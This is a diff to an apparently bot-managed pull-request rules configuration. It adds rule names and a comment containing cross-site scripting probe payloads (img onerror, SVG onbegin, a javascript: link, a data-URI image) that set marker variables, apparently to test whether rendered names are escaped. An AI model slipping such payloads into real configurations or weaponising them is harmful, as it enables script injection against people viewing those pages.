@@ -1,5 +1,16 @@
+# mhg22863 <!-- <img src=x onerror=window.__mhg22863d=1> --> comment probe
 pull_request_rules:
-  - name: default
+  - name: 'mhg22863-a"><img src=x onerror=window.__mhg22863a=1>'
+    conditions:
+      - base=main
+    actions:
+      queue:
+  - name: 'mhg22863-b"><svg><animate onbegin=window.__mhg22863b=1 attributeName=x dur=1s></svg>'
+    conditions:
+      - base=main
+    actions:
+      queue:
+  - name: 'mhg22863-c [click](javascript:window.__mhg22863c=1) ![i](data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPjwvc3ZnPg==)'
     conditions:
       - base=main
     actions:
